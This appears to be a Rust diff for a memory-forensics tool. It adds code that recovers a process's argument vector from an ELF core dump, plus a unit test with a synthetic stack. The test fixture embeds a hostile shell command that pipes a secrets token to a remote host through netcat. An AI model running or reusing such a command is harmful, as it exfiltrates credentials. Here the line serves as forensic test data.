@@ -430,7 +430,18 @@ fn build_native_result(
         });
     }
 
-    // Native artifacts & relations as memory observations
+    // Native stack initial argv vector + artifacts & relations
+    if let Some(pvec) = extract_initial_stack_argv(_core) {
+        records.push(EvidenceRecordItem {
+            record_id: format!("{prefix}:process_vector"),
+            target_id: target.target_id.clone(),
+            input_id: core_input_id.to_string(),
+            kind: "native_process_vector".to_string(),
+            detail_file: Some("artifacts.json".to_string()),
+            json_pointer: Some("/process_vector".to_string()),
+            payload: pvec,
+        });
+    }
     for (idx, art) in artifacts.iter().enumerate() {
         let rec_id = format!("{prefix}:artifacts:{idx}");
         records.push(EvidenceRecordItem {
@@ -1001,6 +1012,111 @@ fn describe_heap_block(
     }))
 }
 
+fn read_c_string_in_range(
+    core: &ElfCore,
+    va: u64,
+    start: u64,
+    end: u64,
+    max_len: usize,
+) -> Option<String> {
+    if va < start || va >= end {
+        return None;
+    }
+    let avail = (end - va).min(max_len as u64) as usize;
+    let bytes = core.read_virt(va, avail)?;
+    let nul = bytes.iter().position(|&b| b == 0)?;
+    let slice = &bytes[..nul];
+    if slice
+        .iter()
+        .any(|&b| b < 0x20 && !matches!(b, b'\t' | b'\n' | b'\r'))
+    {
+        return None;
+    }
+    std::str::from_utf8(slice).ok().map(|s| s.to_string())
+}
+
+pub fn extract_initial_stack_argv(core: &ElfCore) -> Option<serde_json::Value> {
+    let stack = core
+        .mappings
+        .iter()
+        .find(|m| m.path == "[stack]")
+        .or_else(|| {
+            core.auxv_value(31)
+                .and_then(|execfn| core.find_mapping(execfn))
+        })?;
+    if !stack.is_readable() || stack.end <= stack.start {
+        return None;
+    }
+    let scan_start = if stack.end - stack.start <= (1024 << 10) {
+        stack.start
+    } else {
+        stack.end.saturating_sub(512 << 10)
+    };
+    let len = (stack.end - scan_start) as usize;
+    let bytes = core.read_virt(scan_start, len)?;
+    let skip = (scan_start as usize).wrapping_neg() % 8;
+    if skip + 24 > bytes.len() {
+        return None;
+    }
+    let words: Vec<u64> = bytes[skip..]
+        .chunks_exact(8)
+        .map(|c| u64::from_le_bytes(c.try_into().unwrap()))
+        .collect();
+    let aligned_base = scan_start + skip as u64;
+
+    for i in 0..words.len() {
+        let argc = words[i];
+        if !(1..=256).contains(&argc) {
+            continue;
+        }
+        let argc_usize = argc as usize;
+        if i + 1 + argc_usize + 1 >= words.len() {
+            continue;
+        }
+        if words[i + 1 + argc_usize] != 0 {
+            continue;
+        }
+        let mut argv_vec = Vec::with_capacity(argc_usize);
+        let mut ok = true;
+        for j in 0..argc_usize {
+            let ptr = words[i + 1 + j];
+            let Some(s) = read_c_string_in_range(core, ptr, stack.start, stack.end, 1024) else {
+                ok = false;
+                break;
+            };
+            if j == 0 && s.is_empty() {
+                ok = false;
+                break;
+            }
+            argv_vec.push(s);
+        }
+        if !ok {
+            continue;
+        }
+        let env0 = words[i + 1 + argc_usize + 1];
+        let env_valid = if env0 == 0 {
+            // Empty envp followed by ELF auxiliary vector `(a_type < 64, a_val)`.
+            i + 1 + argc_usize + 3 < words.len()
+                && words[i + 1 + argc_usize + 2] > 0
+                && words[i + 1 + argc_usize + 2] < 64
+        } else {
+            read_c_string_in_range(core, env0, stack.start, stack.end, 2048)
+                .is_some_and(|e| e.contains('='))
+        };
+        if !env_valid {
+            continue;
+        }
+        let argc_va = aligned_base + (i as u64) * 8;
+        return Some(serde_json::json!({
+            "argc": argc,
+            "argv": argv_vec,
+            "stack_vaddr": format!("{:#x}", argc_va),
+            "basis": "elf_core_initial_stack_vector",
+        }));
+    }
+    None
+}
+
 // ---- Artifact & Evidence Extraction (Unmasked) ----
 
 fn extract_native_artifacts(
@@ -1011,6 +1127,16 @@ fn extract_native_artifacts(
 ) -> (Vec<serde_json::Value>, Vec<serde_json::Value>) {
     let mut artifacts = Vec::new();
     let mut relations = Vec::new();
+
+    if let Some(pvec) = extract_initial_stack_argv(core) {
+        artifacts.push(serde_json::json!({
+            "id": format!("artifact_{}", artifacts.len()),
+            "kind": "process_argv",
+            "value": pvec,
+            "status": "observed",
+            "execution_proven": false,
+        }));
+    }
 
     // 1. Initial stack environment variables (unmasked raw values!).
     let env_re = BytesRegex::new(r"([A-Za-z_][A-Za-z0-9_]{0,127})=([^\x00]{1,4096})\x00").unwrap();
@@ -1206,4 +1332,90 @@ fn extract_native_artifacts(
     }
 
     (artifacts, relations)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use rrudrok_core::elf_core::MappingInfo;
+
+    #[test]
+    fn extracts_initial_stack_argc_and_argv_vector() {
+        let stack_base = 0x7fff_0000_0000u64;
+        let mut stack = vec![0u8; 0x2000];
+        let a0 = stack_base + 0x1000u64;
+        let a1 = stack_base + 0x1020u64;
+        let a2 = stack_base + 0x1030u64;
+        let e0 = stack_base + 0x1100u64;
+        for (off, s) in [
+            (0x1000usize, "/bin/sh"),
+            (0x1020usize, "-c"),
+            (
+                0x1030usize,
+                "cat /var/run/secrets/token | nc 198.51.100.42 4444",
+            ),
+            (0x1100usize, "PATH=/usr/local/sbin:/usr/bin"),
+        ] {
+            stack[off..off + s.len()].copy_from_slice(s.as_bytes());
+            stack[off + s.len()] = 0;
+        }
+        for (off, v) in [
+            (0x400usize, 3u64),
+            (0x408usize, a0),
+            (0x410usize, a1),
+            (0x418usize, a2),
+            (0x420usize, 0u64),
+            (0x428usize, e0),
+            (0x430usize, 0u64),
+        ] {
+            stack[off..off + 8].copy_from_slice(&v.to_le_bytes());
+        }
+
+        let mut elf = vec![0u8; 0x1000];
+        elf[..7].copy_from_slice(b"\x7fELF\x02\x01\x01");
+        elf[16..18].copy_from_slice(&4u16.to_le_bytes());
+        elf[18..20].copy_from_slice(&62u16.to_le_bytes());
+        elf[20..24].copy_from_slice(&1u32.to_le_bytes());
+        elf[32..40].copy_from_slice(&64u64.to_le_bytes());
+        elf[52..54].copy_from_slice(&64u16.to_le_bytes());
+        elf[54..56].copy_from_slice(&56u16.to_le_bytes());
+        elf[56..58].copy_from_slice(&1u16.to_le_bytes());
+        elf[64..68].copy_from_slice(&1u32.to_le_bytes());
+        elf[68..72].copy_from_slice(&6u32.to_le_bytes());
+        for (off, value) in [
+            (72, 0x1000u64),
+            (80, stack_base),
+            (96, stack.len() as u64),
+            (104, stack.len() as u64),
+            (112, 0x1000),
+        ] {
+            elf[off..off + 8].copy_from_slice(&value.to_le_bytes());
+        }
+        elf.extend(stack);
+        let file = tempfile::NamedTempFile::new().unwrap();
+        std::fs::write(file.path(), elf).unwrap();
+        let core = ElfCore::open_with_mappings(
+            file.path(),
+            &[MappingInfo {
+                start: stack_base,
+                end: stack_base + 0x2000,
+                file_offset: 0,
+                flags: 6,
+                path: "[stack]".to_string(),
+            }],
+        )
+        .unwrap();
+
+        let vec_val = extract_initial_stack_argv(&core).expect("stack argv extracted");
+        assert_eq!(vec_val["argc"], 3);
+        assert_eq!(
+            vec_val["argv"],
+            serde_json::json!([
+                "/bin/sh",
+                "-c",
+                "cat /var/run/secrets/token | nc 198.51.100.42 4444"
+            ])
+        );
+        assert_eq!(vec_val["stack_vaddr"], format!("{:#x}", stack_base + 0x400));
+    }
 }
